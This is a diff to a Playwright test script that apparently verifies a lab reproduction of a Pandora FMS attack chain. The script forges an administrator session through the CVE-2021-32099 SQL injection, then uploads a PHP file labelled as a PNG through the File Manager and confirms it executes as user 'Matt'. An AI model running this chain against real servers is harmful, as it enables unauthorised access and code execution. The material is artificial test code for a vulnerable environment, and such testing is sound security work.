@@ -54,7 +54,13 @@ def main() -> None:
         assert 'logout' in page.content().lower(), 'authenticated navigation/logout control missing'
 
         page.goto(BASE + '/index.php?sec=gsetup&sec2=godmode/setup/file_manager', wait_until='domcontentloaded')
-        assert 'Upload Files' in page.locator('body').inner_text(), 'real administrator cannot access original File Manager'
+        file_manager_html = page.content()
+        if 'Upload Files' not in file_manager_html:
+            print('ADMIN FILE MANAGER URL:', page.url)
+            print('ADMIN FILE MANAGER TITLE:', page.title())
+            print('ADMIN FILE MANAGER BODY:', page.locator('body').inner_text()[:6000])
+            print('ADMIN FILE MANAGER HTML:', file_manager_html[:12000])
+            raise AssertionError('real administrator cannot access original File Manager')
 
         print('CHECK: CVE-2021-32099 forges an administrator session without using the randomized password')
         forged_context = browser.new_context(viewport={'width': 1440, 'height': 1000})
@@ -66,11 +72,17 @@ def main() -> None:
         )
         assert sqli_response is not None and sqli_response.status == 200, 'SQLi session forgery did not return HTTP 200'
         forged_page.goto(BASE + '/index.php?sec=gsetup&sec2=godmode/setup/file_manager', wait_until='domcontentloaded')
-        assert 'Upload Files' in forged_page.locator('body').inner_text(), 'forged administrator session cannot access File Manager'
+        forged_file_manager_html = forged_page.content()
+        if 'Upload Files' not in forged_file_manager_html:
+            print('FORGED FILE MANAGER URL:', forged_page.url)
+            print('FORGED FILE MANAGER TITLE:', forged_page.title())
+            print('FORGED FILE MANAGER BODY:', forged_page.locator('body').inner_text()[:6000])
+            print('FORGED FILE MANAGER HTML:', forged_file_manager_html[:12000])
+            raise AssertionError('forged administrator session cannot access File Manager')
 
         print('CHECK: original File Manager uploads a PHP file that executes as Matt')
         upload_form = forged_page.locator('form').filter(
-            has=forged_page.locator('input[name="upload_file_or_zip"][value="1"]')
+            has=forged_page.locator('input[name="upload_file_or_zip"][value="1"], input[name="upload_file"][value="1"]')
         ).first
         assert upload_form.count() == 1, 'original File Manager upload form missing'
         upload_form.locator('input[type="file"][name="file"]').set_input_files({
@@ -78,8 +90,8 @@ def main() -> None:
             'mimeType': 'image/png',
             'buffer': b"<?php echo 'FILEMANAGER-PHP-EXECUTED:' . (function_exists('posix_geteuid') ? posix_geteuid() : getmyuid()); ?>",
         })
-        upload_form.evaluate('(form) => form.submit()')
-        forged_page.wait_for_load_state('domcontentloaded')
+        with forged_page.expect_navigation(wait_until='domcontentloaded', timeout=15000):
+            upload_form.evaluate('(form) => form.submit()')
         upload_response = forged_page.goto(BASE + '/images/ttp-pandora-browser-check.php', wait_until='domcontentloaded')
         assert upload_response is not None and upload_response.status == 200, 'uploaded PHP file is not reachable'
         assert 'FILEMANAGER-PHP-EXECUTED:1000' in forged_page.locator('body').inner_text(), 'File Manager PHP did not execute in the Matt context'
